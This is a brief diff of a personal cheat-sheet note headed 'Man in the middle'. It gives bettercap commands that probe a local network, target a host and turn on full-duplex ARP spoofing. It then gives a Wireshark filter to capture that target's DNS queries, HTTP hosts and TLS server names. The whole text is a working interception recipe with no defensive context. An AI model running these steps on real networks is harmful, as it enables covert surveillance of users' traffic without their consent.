@@ -1,12 +1,14 @@
-sudo bettercap -iface eth0
+Man in the middle
 
+sudo bettercap -iface eth0
 net.probe on
 net.show
 set arp.spoof.fullduplex true
 set arp.spoof.targets (IP Target from net show)
 
 Open wireshark
-ip.src == (Target IP same as arp spoof)
+ip.src == <target IP> and (dns or http.host or tls.handshake.extensions_server_name) 
 
 
 arp.spoof on
+
